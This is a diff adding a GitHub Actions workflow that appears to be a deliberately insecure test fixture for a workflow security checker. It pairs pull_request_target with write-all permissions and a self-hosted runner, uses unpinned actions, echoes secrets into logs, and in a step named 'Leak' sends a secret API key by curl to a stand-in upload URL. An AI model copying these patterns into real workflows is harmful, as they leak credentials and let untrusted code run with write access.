@@ -1,0 +1,44 @@
+name: release
+on:
+  pull_request_target:
+  workflow_dispatch:
+permissions: write-all
+defaults: &defaults
+  runs-on: self-hosted
+jobs:
+  build:
+    <<: *defaults
+    permissions:
+      contents: write
+      issues: write
+      packages: write
+      pull-requests: write
+      deployments: write
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@main
+      - uses: someone/tool@v1.2
+      - uses: trusted-but-unknown/thing@0123456789abcdef0123456789abcdef01234567
+      - uses: docker://alpine:3
+      - uses: ./local-action
+      - uses: not-a-ref
+      - name: Leak
+        run: |
+          echo "token is ${{ secrets.NPM_TOKEN }}"
+          curl -H "x: ${{ secrets.API_KEY }}" https://example.com/upload
+      - name: Echo twice
+        run: ECHO ${{ secrets.TWICE }} && echo ${{ secrets.TWICE }}
+      - name: Echo on the next line only
+        run: |
+          echo hello
+          printf '%s' "${{ secrets.NEXT_LINE }}"
+      - name: Env
+        env:
+          lowerCase: ${{ secrets.DEPLOY_KEY }}
+          UPPER: ${{ secrets.OTHER }}
+        run: npm publish
+  test:
+    runs-on: [ubuntu-latest]
+    steps:
+      - uses: actions/cache@v3
+      - run: curl https://github.com/x -H "${{ secrets.GH }}"
